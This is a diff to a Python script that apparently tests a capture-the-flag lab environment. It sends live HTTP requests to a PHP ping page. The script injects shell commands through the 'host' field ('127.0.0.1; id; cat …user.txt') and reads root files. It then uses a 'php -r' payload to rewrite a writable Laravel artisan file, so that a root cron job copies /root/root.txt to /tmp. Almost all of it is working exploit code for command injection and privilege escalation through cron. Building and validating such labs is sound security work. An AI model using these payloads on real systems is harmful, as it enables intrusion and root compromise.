@@ -45,7 +45,7 @@ print("PASS 02: PHP mysqli SQL injection, real session auth and seeded DB Flag",
 
 normal=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1"},timeout=12)
 demand(normal.status_code==200 and ("bytes from" in normal.text.lower() or "min/avg" in normal.text.lower()),"Real ping unavailable")
-cmd=http.post(BASE+"/welcome.php",data={"command":"id","host":"; cat /home/noulis/user.txt"},timeout=12)
+cmd=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1; id; cat /home/noulis/user.txt"},timeout=12)
 demand(cmd.status_code==200 and "uid=33(www-data)" in cmd.text and FLAGS["user"] in cmd.text,
        f"Actual www-data command injection or User Flag missing: HTTP {cmd.status_code}, UID visible={'uid=33(www-data)' in cmd.text}, expected flag visible={FLAGS['user'] in cmd.text}")
 print("PASS 03: system ping and PHP exec argument injection; www-data gets User Flag",flush=True)
@@ -54,11 +54,13 @@ print("PASS 03: system ping and PHP exec argument injection; www-data gets User 
 # Keep the genuine Laravel application and append a short root-only proof action
 # at its PHP opening tag, exactly the writable-file cron trust boundary.
 inject='$p="/var/www/laravel/artisan"; $s=file_get_contents($p); $needle="<?php"; $payload="<?php file_put_contents(\\\"/tmp/cronos-root-proof\\\",file_get_contents(\\\"/root/root.txt\\\"));"; if(strpos($s,"cronos-root-proof")===false) file_put_contents($p,str_replace($needle,$payload,$s));'
-payload="php -r "+shlex.quote(inject)
-attack=http.post(BASE+"/welcome.php",data={"command":payload,"host":"127.0.0.1"},timeout=14)
+payload="127.0.0.1; php -r "+shlex.quote(inject)
+before=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1; cat /root/root.txt 2>/dev/null"},timeout=14)
+demand(FLAGS["root"] not in before.text,"Root Flag readable by www-data before cron execution")
+attack=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":payload},timeout=14)
 demand(attack.status_code==200,"Cannot reach command injection to alter writable artisan")
 for t in range(100):
-    probe=http.post(BASE+"/welcome.php",data={"command":"cat /tmp/cronos-root-proof 2>/dev/null","host":" "},timeout=14)
+    probe=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1; cat /tmp/cronos-root-proof 2>/dev/null"},timeout=14)
     if FLAGS["root"] in probe.text:
         print("PASS 04: real root cron executed www-data-owned Laravel artisan and wrote exact Root Flag",flush=True)
         sys.exit(0)
